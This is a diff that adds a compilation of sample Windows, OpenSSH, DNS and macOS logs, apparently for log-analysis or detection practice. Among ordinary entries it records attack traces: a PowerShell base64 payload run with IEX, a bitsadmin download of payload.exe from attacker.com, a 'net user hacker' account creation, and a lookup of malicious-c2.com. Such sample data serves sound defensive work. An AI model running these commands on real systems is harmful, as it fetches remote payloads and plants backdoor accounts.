@@ -1,0 +1,501 @@
+ALL Logs  
+==============
+================
+==============
+Windows Raw Logs 
+===================
+2015-10-18 18:01:33, Info Service_Control_Manager, The Remote Access Connection Manager service was successfully sent a start control.
+2015-10-18 18:01:34, Info Service_Control_Manager, The Performance Logs and Alerts service entered the stopped state.
+2016-09-28 04:30:30, Info CBS Loaded Servicing Stack v6.1.7601.23505 with Core: C:\Windows\winsxs\amd64_microsoft-windows-servicingstack_31bf3856ad364e35_6.1.7601.23505_none_681aa442f6fed7f0\cbscore.dll
+2016-09-28 04:30:31, Info CBS Ending TrustedInstaller initialization.
+2016-09-28 04:30:31, Info CBS Starting the TrustedInstaller main loop.
+2016-09-28 04:30:31, Info CBS TrustedInstaller service starts successfully.
+2016-09-28 04:30:31, Info CBS Startup processing thread terminated normally
+2016-09-28 04:30:31, Info CSI 00000006 Created NT transaction (seq 1) result 0x00000000, handle @0x214
+2016-09-28 04:30:31, Info CSI 00000008 CSI Store 4991456 (0x00000000004c29e0) initialized
+2016-09-28 04:30:31, Info CBS Session: 30546173_4261722401 initialized by client WindowsUpdateAgent.
+2016-09-28 04:30:31, Info CBS NonStart: Success, startup processing not required as expected.
+2016-09-28 04:40:55, Info CBS Idle processing thread terminated normally
+2016-09-28 04:40:55, Info CBS Ending the TrustedInstaller main loop.
+2016-09-28 04:40:55, Info CBS Starting TrustedInstaller finalization.
+2016-09-28 04:40:55, Info CBS Ending TrustedInstaller finalization.
+2016-09-28 04:30:31, Info CBS SQM: Failed to start upload with file pattern: C:\Windows\servicing\sqm\*_std.sqm, flags: 0x2 [HRESULT = 0x80004005 - E_FAIL]
+2016-09-28 04:30:31, Info CBS SQM: Failed to start standard sample upload. [HRESULT = 0x80004005 - E_FAIL]
+2016-09-28 04:30:31, Info CBS SQM: Warning: Failed to upload all unsent reports. [HRESULT = 0x80004005 - E_FAIL]
+2016-09-28 04:30:31, Info CBS Warning: Unrecognized packageExtended attribute.
+2016-09-28 04:30:31, Info CBS Expecting attribute name [HRESULT = 0x800f080d - CBS_E_MANIFEST_INVALID_ITEM]
+2016-09-28 04:30:31, Info CBS Failed to get next element [HRESULT = 0x800f080d - CBS_E_MANIFEST_INVALID_ITEM]
+2016-09-28 04:30:32, Info CBS Failed to internally open package. [HRESULT = 0x800f0805 - CBS_E_INVALID_PACKAGE]
+2016-09-28 04:32:17, Info CBS Failed to create backup log cab. [HRESULT = 0x80070001 - ERROR_INVALID_FUNCTION]
+2016-09-29 00:00:46, Info CBS Offline image is: read-only
+2016-09-29 00:00:46, Info CBS Disabling manifest caching, because the image is not writeable.
+2015-10-18 18:01:35, Error EventLog, The following boot-start or system-start driver(s) failed to load:  Fips
+2015-10-18 18:01:34, Error Service_Control_Manager, The Computer Browser service terminated with the following error:  The system cannot find the file specified.
+2015-10-18 18:01:34, Warning Browser, The browser has forced an election on network \Device\NetBT_Tcpip_{8A631981-807B-460B-A537-8A7B39E6D5E9} because a master browser was stopped.
+2015-10-18 18:01:33, Error Print, The document Remote Desktop Redirected Printer Doc, owned by administrator, failed to print on printer HP LaserJet 5. Data type: RAW. Size of the spool file in bytes: 0.
+2016-09-29 02:04:39, Info CBS Session: 30546354_3356844181 initialized by client WindowsUpdateAgent.
+2016-09-28 04:30:31, Info CSI 00000005 Creating NT transaction (seq 1), objectname [6]"(null)"
+2016-09-29 00:00:46, Info CBS Loading offline registry hive: SYSTEM... from path '\\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\Windows\System32\config\SYSTEM'.
+2026-04-02 23:05:12, Info DNS-Client Event ID: 3008 DNS query is completed for the name google.com, type 1, query options 0x40000000 with status 0x0. The results are: name: google.com type: 1 address: 142.250.190.46
+2026-04-02 23:08:45 ALLOW TCP 192.168.1.15 104.26.10.23 51204 443 0 - 0 0 0 - - - SEND
+2026-04-02 23:08:46 DROP UDP 192.168.1.1 224.0.0.252 5355 5355 0 - - - - - - - RECEIVE
+2026-04-02 22:15:30, Info NetworkProfile Event ID: 10000 Network Connected Name: Home_Network Category: Private Type: Wireless Guid: {A1B2C3D4-E5F6-4A5B-8C9D-0E1F2A3B4C5D}
+Event ID: 4624 Task Category: Logon Level: Information Keywords: Audit Success Subject: Security ID: SYSTEM Account Name: WIN-SRV01$ Account Domain: WORKGROUP New Logon: Security ID: WIN-SRV01\Admin Account Name: Admin Logon ID: 0x1A2B3C Logon Type: 2 Process Information: Process ID: 0x1f4 Process Name: C:\Windows\System32\lsass.exe Network Information: Workstation Name: WIN-SRV01 Source Network Address: 127.0.0.1 Source Port: 0
+Event ID: 4625 Task Category: Logon Level: Information Keywords: Audit Failure Logon Type: 3 Account For Which Logon Failed: Account Name: Administrator Account Domain: WIN-SRV01 Failure Information: Failure Reason: Unknown user name or bad password. Status: 0xC000006D Sub Status: 0xC000006A Network Information: Workstation Name: ATTACK-STATION Source Network Address: 192.168.1.50 Source Port: 54210
+Event ID: 4104 Task Category: Execute a Remote Command Level: Warning Creating Scriptblock text (1 of 1): $s = New-Object IO.MemoryStream(,[Convert]::FromBase64String("H4sIAAAAAAAAAL1W...")); $i = New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress); $r = New-Object IO.StreamReader($i); IEX $r.ReadToEnd(); ScriptBlock ID: b1c2d3e4-f5a6-7b8c-9d0e-1f2a3b4c5d6e Path: C:\Users\Public\backdoor.ps1
+Event ID: 1 UtcTime: 2026-04-02 23:15:42.123 ProcessGuid: {A1B2C3D4-E5F6-7B8C-9D0E-1F2A3B4C5D6E} ProcessId: 4560 Image: C:\Windows\System32\notepad.exe CommandLine: "C:\Windows\System32\notepad.exe" C:\Users\Admin\Desktop\notes.txt User: WIN-SRV01\Admin ParentImage: C:\Windows\explorer.exe
+Event ID: 1 UtcTime: 2026-04-02 23:20:10.555 Image: C:\Windows\System32\bitsadmin.exe CommandLine: bitsadmin /transfer myDownloadJob /download /priority high http://attacker.com/payload.exe C:\Users\Public\payload.exe User: WIN-SRV01\LocalUser ParentImage: C:\Windows\System32\cmd.exe
+Event ID: 1 Image: C:\Windows\System32\cmd.exe User: NT AUTHORITY\SYSTEM IntegrityLevel: System ParentImage: C:\Windows\System32\services.exe CommandLine: C:\Windows\System32\cmd.exe /c "net user hacker Password123 /add"
+
+==========
+Open SSAH
+===========
+Dec 10 09:10:45 LabSZ sshd[24434]: Connection from 103.99.0.122 port 52172 on 192.168.1.100 port 22
+Dec 10 09:10:45 LabSZ sshd[24434]: Client protocol version 2.0; client software version libssh2_1.4.3
+
+Dec 10 10:00:01 LabSZ sshd[25000]: Accepted password for root from 192.168.1.50 port 44321 ssh2
+Dec 10 10:00:01 LabSZ sshd[25000]: pam_unix(sshd:session): session opened for user root by (uid=0)
+Dec 10 10:30:01 LabSZ sshd[25000]: pam_unix(sshd:session): session closed for user root
+
+Dec 10 08:15:20 LabSZ sshd[24300]: Connection closed by authenticating user root 103.99.0.122 port 45678 [preauth]
+Dec 10 08:15:21 LabSZ sshd[24300]: userauth_pubkey: key type ssh-rsa not in AuthorizedKeysFile [preauth]
+
+Dec 10 06:55:46 LabSZ sshd[24200]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=173.234.31.186
+Dec 10 07:13:31 LabSZ sshd[24227]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=5.36.59.76.dynamic-dsl-ip.omantel.net.om user=root
+Dec 10 11:04:21 LabSZ sshd[25505]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=103.99.0.122 user=sshd
+Dec 10 07:13:56 LabSZ sshd[24227]: Disconnecting: Too many authentication failures for root [preauth]
+Dec 10 07:13:56 LabSZ sshd[24227]: PAM service(sshd) ignoring max retries; 6 > 3
+Dec 10 06:55:46 LabSZ sshd[24200]: pam_unix(sshd:auth): check pass; user unknown
+Dec 10 07:13:56 LabSZ sshd[24227]: PAM 5 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=5.36.59.76.dynamic-dsl-ip.omantel.net.om user=root
+
+Dec 10 07:13:33 LabSZ sshd[24227]: Failed password for root from 5.36.59.76 port 48616 ssh2
+Dec 10 11:04:23 LabSZ sshd[25505]: Failed password for sshd from 103.99.0.122 port 50462 ssh2
+Dec 10 06:55:48 LabSZ sshd[24200]: Failed password for invalid user webmaster from 173.234.31.186 port 38926 ssh2
+Dec 10 07:13:56 LabSZ sshd[24227]: message repeated 5 times: [ Failed password for root from 5.36.59.76 port 48616 ssh2]
+Dec 10 07:27:52 LabSZ sshd[24235]: Failed password for root from 112.95.230.3 port 37172 ssh2
+Dec 10 07:32:25 LabSZ sshd[24287]: Failed password for root from 123.235.32.19 port 58942 ssh2
+Dec 10 07:07:40 LabSZ sshd[24206]: Failed password for root from ec2-52-80-34-196.cn-north-1.compute.amazonaws.com.cn port 42801 ssh2
+
+Dec 10 06:55:46 LabSZ sshd[24200]: Invalid user webmaster from 173.234.31.186
+Dec 10 07:33:58 LabSZ sshd[24291]: Invalid user admin from 123.235.32.19
+Dec 10 06:55:46 LabSZ sshd[24200]: input_userauth_request: invalid user webmaster [preauth]
+Dec 10 06:55:48 LabSZ sshd[24200]: Failed password for invalid user webmaster from 173.234.31.186 port 38926 ssh2
+Dec 10 11:04:41 LabSZ sshd[25534]: Disconnecting: Too many authentication failures for invalid user admin [preauth]
+Dec 10 08:24:40 LabSZ sshd[24363]: Connection closed by invalid user 0 5.188.10.180 port 40166 [preauth]
+
+Dec 10 06:55:48 LabSZ sshd[24200]: Connection closed by 173.234.31.186 [preauth]
+Dec 10 07:48:03 LabSZ sshd[24321]: Connection closed by 191.210.223.172 [preauth]
+Dec 10 08:24:40 LabSZ sshd[24363]: Connection closed by invalid user 0 5.188.10.180 port 40166 [preauth]
+
+Dec 10 07:07:45 LabSZ sshd[24206]: Received disconnect from 52.80.34.196: 11: Bye Bye [preauth]
+Dec 10 07:27:52 LabSZ sshd[24235]: Received disconnect from 112.95.230.3: 11: Bye Bye [preauth]
+Dec 10 09:11:31 LabSZ sshd[24445]: error: Received disconnect from 103.99.0.122: 14: No more user authentication methods available. [preauth]
+Dec 10 07:51:15 LabSZ sshd[24324]: error: Received disconnect from 195.154.37.122: 3: com.jcraft.jsch.JSchException: Auth fail [preauth]
+Dec 10 07:56:15 LabSZ sshd[24334]: Received disconnect from 103.207.39.165: 11: Closed due to user request. [preauth]
+
+Dec 10 06:55:46 LabSZ sshd[24200]: reverse mapping checking getaddrinfo for ns.marryaldkfaczcz.com [173.234.31.186] failed - POSSIBLE BREAK-IN ATTEMPT!
+Dec 10 07:48:00 LabSZ sshd[24321]: reverse mapping checking getaddrinfo for 191-210-223-172.user.vivozap.com.br [191.210.223.172] failed - POSSIBLE BREAK-IN ATTEMPT!
+Dec 10 07:13:31 LabSZ sshd[24227]: reverse mapping checking getaddrinfo for 5.36.59.76.dynamic-dsl-ip.omantel.net.om [5.36.59.76] failed - POSSIBLE BREAK-IN ATTEMPT!
+
+Dec 10 07:13:56 LabSZ sshd[24227]: message repeated 5 times: [ Failed password for root from 5.36.59.76 port 48616 ssh2]
+Dec 10 09:12:15 LabSZ sshd[24463]: message repeated 2 times: [ Failed password for root from 103.99.0.122 port 37050 ssh2]
+Dec 10 07:13:56 LabSZ sshd[24227]: PAM 5 more authentication failures; logname= uid=0 euid=0 tty=ssh ruser= rhost=5.36.59.76.dynamic-dsl-ip.omantel.net.om user=root
+Dec 10 09:30:10 LabSZ sshd[24680]: message repeated 3 times: [ Did not receive identification string from 185.190.58.151]
+
+Dec 10 07:13:56 LabSZ sshd[24227]: Disconnecting: Too many authentication failures for root [preauth]
+Dec 10 11:04:41 LabSZ sshd[25534]: Disconnecting: Too many authentication failures for invalid user admin [preauth]
+Dec 10 07:13:56 LabSZ sshd[24227]: PAM service(sshd) ignoring max retries; 6 > 3
+Dec 10 09:11:31 LabSZ sshd[24445]: error: Received disconnect from 103.99.0.122: 14: No more user authentication methods available. [preauth]
+
+Dec 10 09:10:48 LabSZ sshd[24434]: Did not receive identification string from 103.99.0.122
+Dec 10 09:30:10 LabSZ sshd[24680]: message repeated 3 times: [ Did not receive identification string from 185.190.58.151]
+
+Dec 10 06:55:46 LabSZ sshd[24200]: pam_unix(sshd:auth): check pass; user unknown
+Dec 10 07:13:31 LabSZ sshd[24227]: pam_unix(sshd:auth): check pass; user unknown
+
+Dec 10 07:13:56 LabSZ sshd[24227]: PAM service(sshd) ignoring max retries; 6 > 3
+Dec 10 09:12:15 LabSZ sshd[24463]: PAM service(sshd) ignoring max retries; 4 > 3
+
+========================
+DNS logs
+======
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 53922 > 53, DNS Standard query 0x8a06, 254news.co.ke
+2023-08-05 08:03:33.901994: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 56552 > 53, DNS Standard query 0x65b8, 11111.sugarbabysoaps.com
+2023-08-05 08:03:34.687560: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 53608 > 53, DNS Standard query 0x2ece, 255222.xyz
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, domain.lan
+2023-08-05 08:03:32.031967: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 53922, DNS Standard query response 0x8a06, 254news.co.ke, 254news.co.ke 254news.co.ke
+2023-08-05 08:03:34.459301: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 56552, DNS Standard query response 0x25fd, cdn.ampproject.org, cdn.ampproject.org cdn-china.ampproject.org
+2023-08-05 08:03:33.139170: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 63254, DNS Standard query response 0xa495, athletesgolive.com, athletesgolive.com athletesgolive.com athletesgolive.com athletesgolive.com athletesgolive.com athletesgolive.com
+Section Header: 64-bit Windows (23H2), build 22631; Mergecap (Wireshark) 4.0.5 (v4.0.5-0-ge556162d8da3)
+Interface 0: Unnamed, Ethernet (1)
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, domain.lan
+2023-08-05 08:03:33.296231: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 54298, DNS Standard query response 0xcb42, No such name anater.org
+2023-08-05 08:03:33.619474: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, 777clubvulkan9.ru
+2023-08-05 08:03:33.998875: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, 777clubvulkan9.ru
+2023-08-05 08:26:38.212876: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50123 > 53, DNS Standard query 0xab12, ANY google.com
+2023-08-05 08:27:01.455212: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50456 > 53, DNS Standard query 0xcd34, TXT example.com
+2023-08-05 08:03:33.998875: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, v10.lscache4.c.youtube.com
+2023-08-05 08:27:32.265865: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50178, DNS Standard query response 0xef14, ServFail 06452.com.ua
+2023-08-05 08:27:31.956421: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50178 > 53, DNS Standard query 0xef12, PTR 1.68.168.192.in-addr.arpa
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, domain.lan
+2023-08-05 08:03:32.486211: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9406, domain.lan
+2023-08-05 08:03:32.487104: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9406, domain.lan
+2023-08-05 08:03:33.998875: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, v10.lscache4.c.youtube.com
+2023-08-05 08:03:33.999120: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54299 > 53, DNS Standard query 0x24a1, v10.lscache4.c.youtube.com
+2023-08-05 08:03:33.619474: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, 777clubvulkan9.ru
+2023-08-05 08:03:35.112489: E4:E4:C0:12:34:56 > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.75 > 192.168.68.1, UDP 49152 > 53, DNS Standard query 0x3a4b, 777clubvulkan9.ru
+2023-08-05 08:27:32.155551: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50178 > 53, DNS Standard query 0xef14, 06452.com.ua
+2023-08-05 08:27:32.155590: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50179 > 53, DNS Standard query 0xef15, apexsupplychain.com
+2023-08-05 08:27:32.155620: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50180 > 53, DNS Standard query 0xef16, random-sub.domain.lan
+2023-08-05 08:03:33.686003: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 56552 > 53, DNS Standard query 0x3817, a16z.com
+2023-08-05 08:03:33.697652: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54439 > 53, DNS Standard query 0x0fba, admiral-x1000.today
+2023-08-05 08:03:35.152644: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 57587 > 53, DNS Standard query 0x7724, ajax.googleapis.com
+2023-08-05 08:03:35.405301: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 65343 > 53, DNS Standard query 0x4ba4, anatoliypiksaev.ru
+2023-08-05 08:27:05.122341: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 51223 > 53, DNS Standard query 0xbc45, MX outlook.com
+2023-08-05 08:27:10.556212: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 52110 > 53, DNS Standard query 0xde67, SOA domain.lan
+2023-08-05 08:27:15.899321: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 53001 > 53, DNS Standard query 0xfa89, _sip._udp.example.com
+2023-08-05 08:27:35.112233: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 51002, DNS Standard query response 0x3a2b, Truncated, 777clubvulkan9.ru
+2023-08-05 08:27:40.455612: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 52115 > 53, DNS Standard query 0x9e12, RRSIG google.com
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan, OPT
+2023-08-05 08:27:45.122841: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x3a4b, Refused forbidden-site.com
+2023-08-05 08:27:50.455212: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 51223, DNS Standard query response 0x9405, FormErr
+2023-08-05 08:27:55.899321: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 53001, DNS Standard query response 0xbc45, NotImp [Query Type 255]
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, domain.lan, A 192.168.68.1, TTL 60
+2023-08-05 08:03:35.152644: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 57587, DNS Standard query response 0x7724, ajax.googleapis.com, A 142.250.184.202, TTL 86400
+2023-08-05 08:03:33.686003: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 56552 > 53, DNS Standard query 0x3817, RD, a16z.com
+2023-08-05 08:03:33.690112: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 56552, DNS Standard query response 0x3817, RD, RA, a16z.com
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, AA, domain.lan, A 192.168.68.1
+2023-08-05 08:03:33.998875: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, v10.lscache4.c.youtube.com
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, IN domain.lan
+2023-08-05 08:28:10.112233: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 49500 > 53, DNS Standard query 0x1234, TXT CH version.bind
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan
+2023-08-05 08:28:15.556212: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, TCP 51002 > 53, DNS Standard query 0x3a2c, 777clubvulkan9.ru
+2023-08-05 08:27:40.455612: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 52115 > 53, DNS Standard query 0x9e12, RRSIG google.com
+2023-08-05 08:03:31.524466: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50872 > 53, DNS Standard query 0x9405, domain.lan, OPT
+2023-08-05 08:03:31.530370: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50872, DNS Standard query response 0x9405, domain.lan, A 192.168.68.1, TTL 3600
+2023-08-05 08:03:33.619474: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 54298, DNS Standard query response 0x1fc2, 777clubvulkan9.ru, A 104.21.64.12, TTL 5
+2023-08-05 08:27:31.956421: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50178 > 53, DNS Standard query 0xef12, PTR 100.68.168.192.in-addr.arpa
+2023-08-05 08:27:31.957110: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 50178, DNS Standard query response 0xef12, NXDomain 100.68.168.192.in-addr.arpa
+2023-08-05 08:28:05.123456: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 55000 > 53, [Malformed Packet] DNS Standard query 0x0000
+2023-08-05 08:28:05.123510: DC:D8:7C:2D:21:31 > D8:F3:BC:55:F5:1D (0x0800): IPv4, 192.168.68.1 > 192.168.68.62, UDP 53 > 55000, DNS Standard query response 0x0000, FormErr
+2023-08-05 08:28:12.445566: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 1.1.1.1, UDP 50872 > 8080, DNS Standard query 0x44a1, malicious-c2.com
+2023-08-05 08:27:32.155551: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50178 > 53, DNS Standard query 0xef14, 06452.com.ua
+2023-08-05 08:27:32.155590: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 50179 > 53, DNS Standard query 0xef15, apexsupplychain.com
+2023-08-05 08:03:33.998875: D8:F3:BC:55:F5:1D > DC:D8:7C:2D:21:31 (0x0800): IPv4, 192.168.68.62 > 192.168.68.1, UDP 54298 > 53, DNS Standard query 0x1fc2, v10.lscache4.c.youtube.com=================================
+Mac Logs
+===================
+Jul 1 09:01:05 calvisitor-10-105-160-95 com.apple.CDScheduler[43]: Thermal pressure state: 1 Memory pressure state: 0
+Jul 4 04:51:41 airbears2-10-142-110-255 kernel[0]: ARPT: 698898.741521: AirPort_Brcm43xx::powerChange: System Wake - Full Wake/ Dark Wake / Maintenance wake
+Jul 3 19:04:48 calvisitor-10-105-162-32 kernel[0]: hibernate_teardown: wired_pages 544767, free_pages 3578340, active_pages 40000...
+Jul 1 12:52:57 calvisitor-10-105-160-95 kernel[0]: RTC: Maintenance 2017/7/1 19:52:56, sleep 2017/7/1 19:40:18
+Jul 1 10:08:49 calvisitor-10-105-160-95 kernel[0]: IO80211AWDLPeerManager::setAwdlOperatingMode Setting the AWDL operation mode from AUTO to SUSPENDED
+Jul 1 09:25:45 calvisitor-10-105-160-95 kernel[0]: ARPT: 621131.293163: wl0: Roamed or switched channel, reason #8, bssid 5c:50:15:4c:18:13, last RSSI -64
+Jul 1 09:26:43 calvisitor-10-105-160-95 networkd[195]: nw_nat64_post_new_ifstate successfully changed NAT64 ifstate from 0x4 to 0x8000000000000000
+Jul 1 11:43:08 authorMacBook-Pro UserEventAgent[43]: Captive: [CNInfoNetworkActive:1748] en0: SSID 'CalVisitor' making interface primary (cache indicates network not captive)
+Jul 1 10:13:39 calvisitor-10-105-160-95 secd[276]: SOSAccountThisDeviceCanSyncWithCircle sync with device failure: Error Domain=com.apple.security.sos.error Code=1035 "Account identity not set"
+Jul 1 09:32:13 calvisitor-10-105-160-95 kernel[0]: Sandbox: com.apple.Addres(31229) deny(1) network-outbound /private/var/run/mDNSResponder
+Jul 1 11:46:16 calvisitor-10-105-160-95 symptomsd[215]: -[NetworkAnalyticsEngine _writeJournalRecord:...] Hashing of the primary key failed. Dropping the journal record.
+Jul 6 08:33:53 calvisitor-10-105-163-253 Safari[9852]: KeychainGetICDPStatus: keychain: -25300
